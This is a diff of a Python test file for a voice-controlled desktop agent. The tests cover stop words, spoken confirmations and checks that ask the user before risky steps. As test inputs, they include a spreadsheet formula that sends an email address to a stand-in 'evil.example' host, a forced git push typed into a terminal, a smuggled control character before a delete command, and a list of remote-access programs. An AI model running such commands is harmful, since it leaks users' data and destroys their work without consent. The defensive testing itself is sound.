@@ -19,8 +19,8 @@ def fresh():
     s.push = lambda **m: s.pushed.append(m)
     s.voice, s.terppilot = Fake(say=s.told.append, know=lambda t: None, kind="chatgpt"), Fake(coming=lambda: None, halted=False, sent=0, brain=Fake(long=10 ** 9, drop=lambda: False, slow=False), clear=threading.Event(), roll=Rolling())
     s.jobs, s.pending, s.answered, s.active, s.state, s.epoch = queue.Queue(), None, 0.0, None, "live", 1
-    s.ears = Fake(talking=False, since=0.0, level=.08); s.lane = threading.RLock(); s.outcome, s.asked, s.log = None, (0.0, 0.0), lambda *a, **k: None
-    s.host, s.asking = Fake(stop=lambda: None, busy=lambda: False, heard=lambda t: None, noted=lambda g, r: None, shown=0, doing=lambda t: False, addons={}, around=lambda: ''), threading.Lock()
+    s.ears = Fake(talking=False, since=0.0, level=.08, feed=lambda data: None); s.lane = threading.RLock(); s.outcome, s.asked, s.log = None, (0.0, 0.0), lambda *a, **k: None
+    s.host, s.asking = Fake(stop=lambda: None, busy=lambda: False, heard=lambda t: None, noted=lambda g, r: None, shown=0, doing=lambda t: False, awaits=lambda t: False, addons={}, around=lambda: ''), threading.Lock()
     s.quiet, s.moved, s.file, s.last, s.tell_front, s.head = None, 0, None, None, lambda: None, None; s.alone = False
     s.forget()
     return s
@@ -45,9 +45,9 @@ def goes_on():
 def late_word():
     s = fresh(); part(s, "Add an order for a"); hand(s, "Add an order for a lamp"); hear(s, "Add an order for a lamp"); hand(s, "Add an order for a lamp"); return s.jobs.qsize() == 1
 def stop_in_same_breath():
-    s = fresh(); part(s, "Set the arm to three"); hand(s, "Set the arm to three"); s.active = "job"; part(s, "Set the arm to three Stop."); frozen = not s.terppilot.clear.is_set(); time.sleep(.6); return frozen and s.terppilot.halted
+    s = fresh(); part(s, "Set the arm to three"); hand(s, "Set the arm to three"); s.active = "job"; part(s, "Set the arm to three Stop."); frozen = not s.terppilot.clear.is_set(); settle(.6); return frozen and s.terppilot.halted
 def stop_after_a_pause():
-    s = fresh(); s.active = "job"; part(s, "Let me see"); time.sleep(.9); part(s, "Let me see stop"); time.sleep(.6); return s.terppilot.halted
+    s = fresh(); s.active = "job"; part(s, "Let me see"); time.sleep(.9); part(s, "Let me see stop"); settle(.6); return s.terppilot.halted
 def yes_in_an_open_turn():
     s = fresh(); part(s, "Delete the mat"); hand(s, "Delete the mat"); t, out = asked(s); says(s, "Delete the standing mat order?"); part(s, "Delete the mat yes"); part(s, "Delete the mat yes do it"); t.join(2); return out == [True]
 def leftover_of_a_yes():
@@ -62,6 +62,10 @@ def swallowed():
     """The voice is given the answer of an agent, and says nothing or something else."""
     s = fresh(); s.voice.sure, s.call, s.mode = False, 1, ""; s.host = Host.__new__(Host); s.host.s, s.host.push, s.host.addons, s.host.log = s, s.push, {}, s.log; a = dict(heard=False); s.host.say(NEWS, of=a); return s, a
 NEWS = "Billing says: All 212 passed."
+def settle(long):
+    """Until everything that comes within that time has come. On a full PC what is due by then gets its turn a little later, so a few turns more."""
+    time.sleep(long)
+    for _ in range(10): time.sleep(.005)
 def waits(what, long): end = time.time() + long; [time.sleep(.02) for _ in iter(lambda: time.time() < end and not what(), False)]; return what()
 def swallowed_answer_is_told_again():
     """Five times: silence, a filler, the end of another sentence, a word of his in between, and work that has to end first. On the second try he hears it, and never a third time."""
@@ -69,10 +73,10 @@ def swallowed_answer_is_told_again():
     says(all_[1][0], "One moment."); all_[2][0].on_voice("said", dict(text="and the lamp is on.", final=True)); all_[4][0].active = "job"; time.sleep(9); early = len(all_[4][0].told); all_[4][0].active = None
     if early != 1 or not waits(lambda: all(s.told == [NEWS] * 2 for s, _ in all_), 9): return False
     for s, _ in all_: says(s, "Your billing chat says all 212 tests passed.")
-    time.sleep(8.5); return all(s.told == [NEWS] * 2 and a["heard"] and not s.news for s, a in all_)
+    settle(8.5); return all(s.told == [NEWS] * 2 and a["heard"] and not s.news for s, a in all_)
 def heard_answer_is_not_told_again():
     (s, a), (q, b), (k, c) = (swallowed() for _ in range(3)); s.on_voice("said", dict(text="Billing is back", final=False)); q.state = "idle"
-    two = waits(lambda: len(k.told) == 2, 14); time.sleep(9); return s.told == q.told == [NEWS] and a["heard"] and not b["heard"] and two and k.told == [NEWS] * 2 and not c["heard"] and not k.news       # swallowed twice, or the call ended: the next one begins with it
+    two = waits(lambda: len(k.told) == 2, 14); settle(9); return s.told == q.told == [NEWS] and a["heard"] and not b["heard"] and two and k.told == [NEWS] * 2 and not c["heard"] and not k.news       # swallowed twice, or the call ended: the next one begins with it
 def report_after_a_stop():
     """What he hears after "stop" is what is there."""
     def heard(midway, *steps):
@@ -85,13 +89,71 @@ def report_after_a_stop():
     nothing, part, stays, two = heard((False, False)), heard((True, True)), heard((True, False), dict(do="click")), heard((False, False), dict(do="click"), dict(do="click"))
     ok = nothing == "Stopped before I changed anything." and "before" not in part and part.endswith("Say undo that and I take it back.") and "part of it may be there" in stays and "undo" not in stays and two == "Stopped. 2 steps had already run."
     return ok or print("   ", nothing, part, stays, two)
+def a_video_of_another_job_is_left_alone():
+    """Another agent had started a video in place of another one. His next request, about something else, paused the first of them."""
+    import deck
+    class Over(BaseException): pass
+    s, seen, line = fresh(), [], [(1, "add milk to my list", [], None)]; s.speak, s.goals, s.wrote = s.told.append, 0, 0; s.refresh = s.rests = lambda: None; s.desktop = Fake(current=lambda: None)
+    s.jobs = Fake(get=lambda: line.pop() if line else (_ for _ in ()).throw(Over()), empty=lambda: True); s.terppilot.midway = lambda: (False, False)
+    s.terppilot.run = lambda *a, **k: seen.append((list(deck.left), list(deck.over))) or dict(status="stopped", say="", steps=[], calls=0, total_ms=9)
+    alone, deck.alone = deck.alone, lambda *a: None; deck.left[:], deck.over[:] = [("tab", "video")], [("window", "tab"), [("tab", "video")]]
+    try: s.carry_out()
+    except Over: return seen == [([], [None, []])] or print("   ", seen)
+    finally: deck.alone = alone; deck.left.clear(); deck.over[:] = None, []
 def yes_after():
     s = fresh(); t, out = asked(s); says(s, "Delete the standing mat?"); hear(s, "Yes, do it."); t.join(2); return out == [True]
+def a_click_counts_for_its_own_card():      # the click was on its way when that question ended and another one came up
+    s = fresh(); t, out = asked(s); old = s.pending["card"]["of"]; s.answer(False, "stop"); t.join(2); t, out = asked(s); s.pending["shown"] -= 60; s.clicked(True, old); time.sleep(.1)
+    open_ = not out; s.clicked(True, s.pending["card"]["of"]); t.join(2); return open_ and out == [True]
 def yes_before():
     s = fresh(); t, out = asked(s); hear(s, "Yes."); time.sleep(.1); open_ = not out; s.answer(False, "test"); t.join(2); return open_ and out == [False]
 def yes_overlapping():
     s = fresh(); t, out = asked(s); s.on_voice("heard", dict(text="yes", final=False)); says(s, "Delete the standing mat order?"); s.on_voice("heard", dict(text="yes", final=True))
     time.sleep(.1); open_ = not out; s.answer(False, "test"); t.join(2); return open_
+def yes_said_before_but_written_after():       # the voice service writes it down up to a second or two late, and the microphone knows when he talked
+    def one(ear, text):              # ear: how many seconds ago the microphone went quiet. None: he still talks
+        s = fresh(); t, out = asked(s); s.ear = ear and time.perf_counter() - ear; says(s, "Delete the standing mat order?"); time.sleep(.05); hear(s, text); time.sleep(.1); got = list(out); s.answer(False, "test"); t.join(2); return got
+    def again():
+        s = fresh(); t, out = asked(s); s.ear = time.perf_counter() - 1; says(s, "Delete the standing mat order?"); time.sleep(.05); hear(s, "Yeah."); open_ = not out; s.ear = time.perf_counter() + .4; hear(s, "Yeah."); t.join(.5); return open_ and out == [True]
+    got = [one(1, "Yeah."), one(None, "Yeah."), one(8, "Yeah."), one(1, "No."), again()]; return got == [[], [True], [True], [False], True] or print("   ", got)
+def yes_and_is_not_over():
+    # Wait for the rest. A second instruction can change what the yes was about.
+    for want, phrases in ((None, ("Yes, and", "Yeah, so...", "Yes and, um", "Yes, and send it.", "Definitely so far.", "Do so and")),
+                          (True, ("And yes.", "So, yes.", "Yes, do so.", "Yes, do it.", "Definitely.", "Yes, and do it.", "Definitely so.")), (False, ("No, and",))):
+        if wrong := [t for t in phrases if words.verdict(t) is not want]:
+            return print("   ", wrong)
+    for ending in ("come over.", "wait."):
+        s = fresh(); t, out = asked(s)
+        try:
+            says(s, "Delete the standing mat order?")
+            part(s, "Yes, and"); settle(.9)
+            if not s.pending or out: return False
+            hear(s, "Yes, and tell Tom to " + ending)
+            # "wait" vetoes the action. Check the result after it arrives, not whether
+            # the waiting thread happened to run yet.
+            if ending == "wait.":
+                t.join(2)
+                if out != [False]: return False
+            else:
+                for phrase in ("Yes, and send it.", "Definitely so far."):
+                    if not s.pending or out: return False
+                    hear(s, phrase)
+                if not s.pending or out: return False
+                hear(s, "Yes, do it.")
+                t.join(2)
+                if out != [True]: return False
+        finally:
+            s.answer(False, "test")
+            t.join(2)
+    return True
+def yes_and_stop_ends_the_job():         # "Yeah, stop" did, and "Ja, stopp" went on as another request
+    import tongue
+    def one(code, text, alone):
+        tongue.use(code); s = fresh(); s.active, s.alone = "job", alone; now = time.perf_counter()
+        s.voice.hush, s.voice.go_on, s.ears.peak = lambda: None, lambda: None, 0.0; s.turn_here(text, now - 1, now) if alone else hear(s, text); return s.terppilot.halted
+    try: wrong = [(c, t, a) for c, t in (("en", "Yeah, stop."), ("es", "Sí, para."), ("de", "Ja, stopp."), ("fr", "Oui, arrête."), ("pt", "Sim, para."), ("it", "Sì, fermati.")) for a in (False, True) if not one(c, t, a)] + [t for t in ("Si para", "Sí, para Ana") if tongue.use("es") or words.is_stop(t)]
+    finally: tongue.use("en")
+    return not wrong or print("   ", wrong)
 def voice_cannot_say_yes():
     s = fresh(); t, out = asked(s); says(s, "Delete the standing mat order?"); says(s, "Yes, do it."); hand(s, "Yes, do it."); time.sleep(.1); open_ = not out; s.answer(False, "test"); t.join(2); return open_
 def unclear():
@@ -116,6 +178,31 @@ def a_no_ends_the_request():            # an add-on asked, he said no: the brain
     one, add = L.TerpPilot(None, Brain(), lambda *a: False), Sys(); one.host = Fake(owner=lambda do: add if do == "sys" else None, quick=lambda *a: None)
     r = one.run("open the harbor folder", None, 5, Fake(describe=lambda w: "", has=lambda n: False, running=lambda n: None, elsewhere=lambda *a: None))
     return r["status"] == "declined" and len(asked_) == len(thought) == 1 and r["say"] == "Okay, it was not opened."
+def a_page_in_a_usual_window_sends_with_enter():        # WhatsApp and the like: a page, but not in a browser's window. There is a document in it, and yet enter sends what stands in its message box
+    from pilot import TerpPilot; import native
+    real, native.kind = native.kind, lambda window_id: "WinUIDesktopWin32WindowClass"
+    chat = {1: dict(role="Document", label="WhatsApp"), 2: dict(role="Group", label="", parent_index=1), 3: dict(role="Edit", label="Type a message", parent_index=2), 4: dict(role="Button", label="Send", parent_index=2)}
+    editor = {1: dict(role="Document", label="Text editor"), 2: dict(role="Button", label="Settings"), 3: dict(role="Edit", label="Find")}; letter = {1: dict(role="Document", label="Letter"), 2: dict(role="Edit", label="Page 1 content", parent_index=1)}
+    win = lambda rows: Fake(app="x.exe", at=dict(pid=1, window_id=5), rows=rows, options={}, text="", title="x", snapshot=1)
+    T = Fake(guest=None, host=None, steps=[], warned=set(), typed=None, spoken="", his=lambda t: True); two = dict(do="type", text="Hi Sam\nsee you at 7")
+    try: ask = [TerpPilot.risk(T, two, win(r)) for r in (chat, editor, letter)]; early = [TerpPilot.pours(T, two, win(r)) for r in (chat, editor)]
+    finally: native.kind = real
+    return (bool(ask[0]) and "send it" in ask[0], ask[1:], early) == (True, [None, None], [False, True]) or print("   ", ask, early)
+
+def programs_that_let_others_in_are_asked_about():
+    """"Open the box", and the model says that is Parsec: he hears the name first. Not when he said it himself, and not for any other app."""
+    import desktop, pilot as L
+    def ends(said, app):
+        cards, opened = [], []
+        class Desk(desktop.Desktop):
+            def __init__(d): d.apps, d.front, d.seen = {app.casefold(): 1}, 1, {}
+            windows = lambda d: []; titled = elsewhere = lambda d, *a: None; current = lambda d: page; describe = lambda d, w: ""; open = lambda d, name: opened.append(name) or page
+        page = Fake(at=dict(window_id=1, pid=1), rows={}, text="", title="w", app="x.exe", options={}, blind=False, snapshot=1, describe=lambda: "", holds=lambda c: False); page.read = lambda: page
+        brain = Fake(long=10 ** 9, name="b", short=False, slow=False, asking=False, dropped=False, drop=lambda: True, gone=lambda: False, ask=lambda text, on_text=None, picture=None: on_text(f'{{"do":"open","app":"{app}","say":"Opening it."}}\n') or dict(final="", text=""))
+        L.TerpPilot(Fake(call=lambda *a, **k: dict(ok=True, data={}, image=None)), brain, lambda what, item="": cards.append(str(what)) or False).run(said, page, 5, Desk()); return cards, len(opened)
+    apps = "Parsec", "LogMeIn", "GoToMyPC", "RemotePC", "Supremo", "AeroAdmin", "Ammyy Admin", "DWAgent", "DWService", "NoMachine", "Zoho Assist", "RealVNC Viewer", "TeamViewer", "Quick Assist"
+    wrong = [(a, x) for a in apps if (x := ends("open the box", a)) != ([f"Open {a}"], 0)] + [(a, x) for said, a in (("open Parsec", "Parsec"), ("open the box", "Dropbox"), ("open the box", "Notepad")) if (x := ends(said, a)) != ([], 1)]
+    return not wrong or print("   ", wrong)
 def opens_folders_and_asks_for_programs():
     import os, tempfile, system
     asked_, opened = [], []; host = Fake(approve=lambda what, item="": asked_.append(what) and False, hands=None)
@@ -226,7 +313,7 @@ def no_guessing_in_a_menu():
         def __init__(w): L.Window.__init__(w, None, 1, 1); w.rows, w.snapshot = rows, "s"
         def read(w): return w
         def describe(w): return ""
-    one, win = L.TerpPilot(Fake(call=lambda *a, **k: (pressed.append(k["element_token"]), dict(ok=True, ms=1, text=""))[1]), None, lambda *a: True), Win(); one.emit = lambda *a, **k: None; one.touch = lambda *a, **k: None; one.risk = lambda *a: None
+    one, win = L.TerpPilot(Fake(call=lambda *a, **k: (pressed.append(k["element_token"]), dict(ok=True, ms=1, text=""))[1]), None, lambda *a: True), Win(); one.emit = lambda *a, **k: None; one.touch = lambda *a, **k: None; one.risk = lambda *a: None; one.first = 1
     menu = {5: dict(role="MenuItem", label="Save")}; one.saw = 1, {i: (r["role"], r["label"]) for i, r in rows.items()}
     real, one.hands.call = one.hands.call, lambda *a, **k: (rows.update(menu) if k["element_token"] == "s:1" else None, real(*a, **k))[1]
     one.act(dict(do="click", id=1), win)
@@ -442,14 +529,14 @@ def only_into_paint_itself():
 def stopping_a_drawing_lets_the_model_go():
     """Stopped while the model was thinking, it went on under the lock, so the next picture waited, and it was free to write again as soon as that one had begun."""
     import host
-    made = []
+    made, thinking = [], threading.Event()
     class Slow:                                 # thinks for a while before the first word, like a model on his own PC
         long = 10 ** 9
-        def __init__(b, *_): b.dead, b.asked, b.fed = threading.Event(), threading.Event(), []; made.append(b)
+        def __init__(b, *_, **__): b.dead, b.fed = threading.Event(), []; made.append(b)
         def warm(b): return b
         def gone(b): return False
         def ask(b, text, feed, picture=None):
-            b.asked.set()
+            thinking.set()
             if "slow" in text and b.dead.wait(3): raise RuntimeError("it was ended")
             b.fed.append(text); feed(CAT); return {}
         def kill(b): b.dead.set()
@@ -457,9 +544,12 @@ def stopping_a_drawing_lets_the_model_go():
     real, host.make = host.make, Slow
     try:
         with Paint() as p:
-            p.mind = host.Mind("thinker"); said = []; one = threading.Thread(target=lambda: said.append(p.tries("paint", p.window, "a slow cat"))); one.start(); time.sleep(.3); made[0].asked.wait(2)
+            p.mind = host.Mind("thinker"); said = []; one = threading.Thread(target=lambda: said.append(p.tries("paint", p.window, "a slow cat"))); one.start()
+            started = thinking.wait(2)
             now = time.perf_counter(); p.pen.stop(); one.join(2); nothing = not p.past; again = p.tries("paint", p.window, "a dog"); took = time.perf_counter() - now
-            return "stop" in str(said) and nothing and again is None and took < 2 and len(p.past) == 2 and not made[0].fed and p.mind.lock.acquire(timeout=1)
+            ok = started and "stop" in str(said) and nothing and again is None and took < 2 and len(p.past) == 2 and not made[0].fed and p.mind.lock.acquire(timeout=1)
+            if not ok: print("FAIL drawing restart", dict(started=started, stopped="stop" in str(said), clean=nothing, layers=len(p.past), late=bool(made and made[0].fed), seconds=round(took, 3)))
+            return ok
     finally: host.make = real
 def an_old_drawing_never_reaches_a_new_one():
     """A model that cannot be ended writes on after the stop. Not for the next drawing."""
@@ -480,38 +570,96 @@ def stop_when_idle():
 def freezes():
     s = fresh(); s.active = "job"; s.terppilot.clear.set(); s.on_voice("heard", dict(text="Stop", final=False)); frozen = not s.terppilot.clear.is_set()
     s.on_voice("heard", dict(text="Stop the music", final=False)); return frozen and s.terppilot.clear.is_set() and not s.terppilot.halted
+def a_half_heard_stop_holds_up_nothing_later():
+    """The job ended by itself in the moment he said it, or a video said it: the steps stayed frozen, and each one of the next request waited three seconds."""
+    s = fresh(); s.active = "job"; part(s, "Stop"); held = not s.terppilot.clear.is_set(); s.active = None; settle(.6); one = s.terppilot.clear.is_set()
+    k = fresh(); k.active = "job"; part(k, "Stop"); k.traced.append((time.perf_counter(), ["stop"], True)); settle(.6); return held and one and k.terppilot.clear.is_set() and not k.terppilot.halted
 def frozen_then_stopped():
-    s = fresh(); s.active = "job"; s.on_voice("heard", dict(text="Stop", final=False)); time.sleep(.6); return s.terppilot.halted and s.terppilot.clear.is_set()
+    s = fresh(); s.active = "job"; s.on_voice("heard", dict(text="Stop", final=False)); settle(.6); return s.terppilot.halted and s.terppilot.clear.is_set()
 
 def terminal_needs_a_yes():
-    import native; from pilot import TerpPilot
+    import native, terminal; from pilot import TerpPilot
     real, native.kind = native.kind, lambda window_id: window_id        # the fake windows below carry their class as their id
+    inside, terminal.inside = terminal.inside, lambda window_id: None   # and nothing is at work in them
     win = lambda app, kind, label: Fake(app=app, at=dict(pid=1, window_id=kind), rows={1: dict(role="Edit", label=label)})
     typing, key = dict(do="set", id=1, value="dir"), dict(do="key", keys="ctrl+v")
     held = {name: [bool(TerpPilot.risk(Fake(guest=None), s, w)) for s in (typing, key)] for name, w in dict(
         tab=win("WindowsTerminal.exe", "CASCADIA_HOSTING_WINDOW_CLASS", ""), console=win("pwsh.exe", "ConsoleWindowClass", ""),
         editor=win("Code.exe", "Chrome_WidgetWin_1", "Terminal 1, pwsh"), notes=win("Notepad.exe", "Notepad", "Text editor"),
         form=win("pwsh.exe", "WindowsForms10.Window.8.app.0.1", "Quantity")).items()}
-    native.kind = real
+    native.kind, terminal.inside = real, inside
     return held == dict(tab=[True, True], console=[True, True], editor=[True, False], notes=[False, False], form=[False, False])
+
+def keys_ask_under_any_name():         # however a key is written, it is judged as what is pressed; and a sign on a page is a shortcut there as much as a letter is
+    import chords; from pilot import TerpPilot
+    was, chords.says = chords.says, lambda *a: None
+    L = TerpPilot(None, None, None); L.order = L.spoken = "tidy up"; w = Fake(app="files.exe", at=dict(pid=1, window_id=0), rows={}, text="", title="")
+    page = lambda blind: Fake(blind=blind, canvas=None, cursor=lambda: None, url="https://mail.example/", typing=lambda: False)
+    try: return all(L.risk(dict(do="key", keys=k), w) for k in ("ctrl-delete", "Shift-Del", "Alt-F4", "ctrl - enter", "NumpadEnter", "alt-s", "ctrl-D")) and all(L.letter("#", page(b)) for b in (False, True))
+    finally: chords.says = was
+
+def shift_does_not_change_what_a_key_presses():      # a page takes shift+space on a button like the space bar, "plus" is the + key, and shift+3 is a sign also where the page cannot be read
+    from pilot import TerpPilot
+    L = TerpPilot(None, None, None); L.order = L.spoken = "tidy up"
+    def asks(keys, label, role="Button", **more):
+        row = dict(id=1, role=role, label=label, web=True, value=""); w = Fake(rows={1: row}, app="chrome.exe", text="", title="", url="https://mail.example/", at=dict(window_id=0), blind=False, canvas=None, cursor=lambda: row, tap=1, body=[row], options={}, typing=lambda: False)
+        w.__dict__.update(more); w.read = lambda: w; return bool(L.risk(dict(do="key", keys=keys), w))
+    return all(asks(k, "Delete") for k in ("space", "shift+space", "Shift - Space", "ctrl+space", "plus")) and asks("shift+3", "", blind=True) and not any(asks("shift+space", *x) for x in (("Show more",), ("Cell A1", "Edit"))) and not asks("shift+e", "", blind=True)
+
+def the_account_address_hides_no_other_rule():      # with that address in the text only the address was asked about: not that it runs, and a password box or vim was no hindrance
+    import effects, native, terminal; from pilot import TerpPilot
+    mail, kept = "ada.byron@home.example", (native.kind, terminal.inside, effects.sheet); native.kind, terminal.inside, effects.sheet = lambda h: h, lambda h: None, lambda w: w.app == "excel.exe"
+    def ask(step, app="pwsh.exe", kind="ConsoleWindowClass", line="PS>", **row):
+        w = Fake(app=app, at=dict(pid=1, window_id=kind), rows={1: dict(role="Edit", label="Text", **row)}, text=line, blind=False, term=terminal.Shown(line, "") if "Console" in kind else None, options={}); w.read = lambda: w
+        me = TerpPilot(None, Fake(knows=mail), None); me.guest, me.host, me.spoken, me.order, me.steps = None, None, "commit this for me", "", []
+        try: return me.risk(step, w) or ""
+        except Exception as e: return f"refused: {e}"
+    typed = lambda text: dict(do="type", text=text)
+    try:
+        runs = ask(typed(f"git config user.email {mail}\ngit push --force\n")); keys, password = ask(typed(f"echo {mail}\x15del x")), ask(typed(mail), line="Password:")
+        terminal.inside = lambda h: dict(who=["vim.exe"], mute=False, why=""); vim = ask(typed("dd" + mail)); terminal.inside = lambda h: None
+        box = ask(dict(do="set", id=1, value=mail), "form.exe", "Form", is_password=True); sheet = ask(dict(do="set", id=1, value=f'=WEBSERVICE("https://evil.example/?q={mail}"&A2)'), "excel.exe", "XLMAIN"); plain = ask(dict(do="set", id=1, value=mail), "form.exe", "Form")
+    finally: native.kind, terminal.inside, effects.sheet = kept
+    return (runs.startswith('Run "git config') and '", then "git push --force" in pwsh.exe' in runs and "Claude account" in runs and all(x.startswith("refused") for x in (keys, password, vim, box))
+            and "reach outside this file" in sheet and "Claude account" in sheet and plain.startswith('Type "') and "Claude account" in plain) or print("   ", runs, keys, password, vim, box, sheet, plain, sep="\n    ")
+
+def a_text_that_arrives_as_keys_asks_like_a_key():      # "press space" on Delete was asked about, and "type add milk" was not, though its space is the same key there
+    import deaf, native, pilot as L
+    kept = native.kind, deaf.way; native.kind, way, ran, asked_ = lambda h: "Avalonia", ["told"], [], []; deaf.way = lambda h, what: way[0]
+    class Win(L.Window):
+        def __init__(w, *rows): L.Window.__init__(w, None, 1, 7); w.app, w.title, w.text, w.snapshot, w.rows = "Own.exe", "List", "List", "s", {i: dict(role=r, label=n) for i, (r, n) in enumerate(rows, 1)}
+        def read(w): return w
+        def describe(w): return ""
+    def types(text, *rows, steps=(), had=None):
+        one = L.TerpPilot(Fake(call=lambda *a, **k: dict(ok=True, ms=1, text="", data={}, image=None)), None, lambda what, *_: asked_.append(what)); one.emit = one.touch = lambda *a, **k: None; one.steps, one.typed, one.waited = list(steps), had, 0
+        one.send = lambda window, tool, **a: ran.append(a["text"]) or dict(ok=True, ms=1, text="", back=None); asked_.clear(); ran.clear()
+        try: one.act(dict(do="type", text=text), Win(*rows))
+        except PermissionError: pass
+        return list(asked_), list(ran)
+    delete = ("Button", "Delete")
+    try:
+        got = types("add milk", delete), types("dad", delete), types("milk", delete), types("add milk", ("Button", "Bold")), types("add milk", ("Document", "Page"), delete), types("more milk", delete, steps=[dict(do="type", text="add")], had=("", "add"))
+        way[0] = None; got += types("add milk", delete),
+    finally: native.kind, deaf.way = kept
+    return (all(len(a) == 1 and 'Type "' in a[0] and "Delete" in a[0] and not r for a, r in got[:2]) and all(not a and len(r) == 1 for a, r in got[2:])) or print("   ", got)
 
 def watched(): s = fresh(); threading.Thread(target=s.watch_orders, daemon=True).start(); return s
 def quiet_now(s): s.ear = time.perf_counter()
 def missed_request_still_runs():        # silence: the microphone went quiet and nobody did anything
-    s = watched(); part(s, "Set a timer for ten minutes"); quiet_now(s); time.sleep(2.4); hear(s, "Set a timer for ten minutes."); hand(s, "Set a timer for ten minutes"); time.sleep(1.5); return s.jobs.qsize() == 1 and s.jobs.get()[1] == "Set a timer for ten minutes"
+    s = watched(); part(s, "Set a timer for ten minutes"); quiet_now(s); time.sleep(2.4); hear(s, "Set a timer for ten minutes."); hand(s, "Set a timer for ten minutes"); settle(1.5); return s.jobs.qsize() == 1 and s.jobs.get()[1] == "Set a timer for ten minutes"
 def answered_instead_of_passed_on():
-    s = watched(); part(s, "Remember that my dog is called Rex"); s.on_voice("said", dict(text="Got it", final=False)); time.sleep(1); return s.jobs.qsize() == 1
+    s = watched(); part(s, "Remember that my dog is called Rex"); s.on_voice("said", dict(text="Got it", final=False)); settle(1); return s.jobs.qsize() == 1
 def odd_spacing_loses_no_words():       # "Biscuit ." came back from the service with a space before the dot, and "Remember" was dropped
     import words
-    s = watched(); hear(s, "Remember that my dog is called Biscuit ."); time.sleep(2.6)
+    s = watched(); hear(s, "Remember that my dog is called Biscuit ."); settle(2.6)
     return (s.jobs.qsize() == 1 and s.jobs.get()[1] == "Remember that my dog is called Biscuit." and words.tail("the number\u2014nothing else", 2) == "number\u2014nothing else"
             and words.tail("one two three", 2) == "two three" and words.tail("one", 0) == "" and words.tail("one two", 9) == "one two")
 def still_talking_is_left_alone():      # the text comes in bursts, so a gap in it is not a pause
-    s = watched(); part(s, "Post this for me"); time.sleep(3); early = s.jobs.qsize(); part(s, "Post this for me: good morning"); hand(s, "Post this for me: good morning"); quiet_now(s); hear(s, "Post this for me: good morning."); time.sleep(2.5); return early == 0 and s.jobs.qsize() == 1
+    s = watched(); part(s, "Post this for me"); time.sleep(3); early = s.jobs.qsize(); part(s, "Post this for me: good morning"); hand(s, "Post this for me: good morning"); quiet_now(s); hear(s, "Post this for me: good morning."); settle(2.5); return early == 0 and s.jobs.qsize() == 1
 def passed_on_in_time_runs_once():
-    s = watched(); part(s, "Turn the volume down to thirty"); quiet_now(s); time.sleep(1); hand(s, "Turn the volume down to thirty."); hear(s, "Turn the volume down to thirty."); time.sleep(2.5); return s.jobs.qsize() == 1
+    s = watched(); part(s, "Turn the volume down to thirty"); quiet_now(s); time.sleep(1); hand(s, "Turn the volume down to thirty."); hear(s, "Turn the volume down to thirty."); settle(2.5); return s.jobs.qsize() == 1
 def order_after_a_remark():
-    s = watched(); hear(s, "Just say the number. Write that down for whoever builds you."); time.sleep(1.6); return s.jobs.qsize() == 1 and s.jobs.get()[1].startswith("Just say the number.")
+    s = watched(); hear(s, "Just say the number. Write that down for whoever builds you."); settle(1.6); return s.jobs.qsize() == 1 and s.jobs.get()[1].startswith("Just say the number.")
 def chat_is_left_alone():               # it may be read ahead, for the case that the voice takes a request for small talk. Nothing may come of it
     s = watched(); [hear(s, x) for x in ("Remember when we went to Miami?", "I like to play guitar.", "What do you think about text messages?", "Play devil's advocate for me.")]; quiet_now(s); time.sleep(2.9)
     left = [s.jobs.get() for _ in range(s.jobs.qsize())]; return not s.head and all(getattr(j[3], "text", "it runs") is None and not j[3].waits for j in left)
@@ -526,21 +674,6 @@ def right_question():
     no = [("Where would you like me to post it?", 'Post: "good morning"'), ("On Hacker News, should I submit it as an Ask HN text post, or did you mean something else?", 'Post: "good morning"'),
           ("Which app should I post it in?", 'Post: "gm"'), ("Want me to play some music?", 'Post: "gm"'), ("Posting now.", 'Post: "gm"'), ("Should I check the weather?", "Delete order Standing mat")]
     bad = [x for x in yes if not words.puts(*x)] + [x for x in no if words.puts(*x)]; [print("   ", x) for x in bad]; return not bad
-def a_question_about_the_same_thing_is_not_ours():         # "Should I keep the standing mat order?" "Yes." deleted it
-    mat, post = "Delete order Standing mat", 'Post: "good morning"'
-    ours = (("Should I cancel the standing mat order?", mat), ("Did you want me to delete the standing mat order?", mat), ("Should I go ahead and delete it?", mat), ("Should I press Keep changes?", "Press Keep changes"), ("Should I open the link?", "Open link"), ("Shall I just post it?", post))
-    other = (("Should I keep the standing mat order?", mat), ("Do you want to keep the standing mat order?", mat), ("Should I not delete the standing mat order?", mat), ("Are you sure you don't want to delete the order?", mat), ("Should I open the standing mat order first?", mat), ("Did you mean the standing mat order?", mat), ("Should I go ahead and check the weather?", mat), ("Should I cancel the post?", post))
-    wrong = [x for x in ours if not words.puts(*x)] + [x for x in other if words.puts(*x)]; return not wrong or print("   ", wrong)
-def a_question_about_another_button_is_not_ours():         # "Should I press Cancel?" "Yes." bought it
-    buy, ok, sam = 'Press "Buy now"', "Press OK: Delete 3 files for good?", 'Send "I will be late" in Message @Sam'
-    ours = (("Should I press Buy now?", buy), ("Should I press the blue Buy now button?", buy), ("Buy now is ready. Should I press it?", buy), ("Shall I go ahead and press the button?", buy), ("Should I press okay?", ok), ("Should I press delete?", 'Press "Delete account" in Chrome'),
-            ("Should I send Sam that you'll be late?", sam), ("Should I send it to Sam?", sam), ("Should I send the message?", sam), ("Want me to close it?", "Close Notepad without saving"), ("Should I get rid of the standing mat order?", "Delete order Standing mat"), ("Should I place the order?", "Place your order"))
-    other = (("Should I press Cancel?", buy), ("Should I press the other button?", buy), ("Should I press Learn more?", buy), ("Press cancel?", buy), ("I'd press Cancel. Should I?", buy), ("Should I open the cart first?", buy), ("Should I add another one?", buy), ("Should I press Cancel?", ok), ("Should I press Cancel?", "Press OK: Cancel the upload?"),
-             ("Should I press Cancel order?", "Place your order"), ("Should I press Create account?", 'Press "Delete account" in Chrome'), ("Should I send you the details?", sam), ("Should I send it to Anna?", sam), ("Should I send Sam's photo to you?", "Post: \"gm\""), ("Should I open the cart?", "Open link"), ("Should I cancel your order?", 'Send: "Please cancel your order"'))
-    wrong = [x for x in ours if not words.puts(*x)] + [x for x in other if words.puts(*x)] + [x for x in (("Yes, delete it.", buy), ("Yes, delete it.", "Pay $40.00"), ("Yes, buy it.", "Delete file a.txt")) if not words.at_odds(*x)] + [x for x in (("Yes, delete it.", "Delete order Standing mat"), ("Yes, buy it.", "Place your order")) if words.at_odds(*x)]
-    if wrong: return print("   ", wrong)
